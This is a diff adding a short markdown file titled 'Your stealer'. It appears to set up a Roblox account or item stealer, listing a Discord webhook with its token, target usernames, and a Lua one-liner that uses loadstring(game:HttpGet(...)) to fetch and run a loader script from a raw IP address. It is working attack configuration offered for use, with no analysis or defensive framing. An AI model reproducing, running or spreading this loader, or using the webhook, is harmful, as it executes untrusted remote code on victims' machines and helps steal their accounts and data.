@@ -1,0 +1,6 @@
+# Your stealer
+webhook: ``https://discord.com/api/webhooks/1431321627240697917/GaMoVjvFYCZ6T22Z6pGj-ffM9FqMManJd81YVUC0cCEj0ODXQM9J8IWaaidvuqdPDDHk``
+usernames: ``iamsocool12344567890, User``
+```lua
+ID="b66a569d-fc07-4422-9ce7-21f4506c49e2";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()```
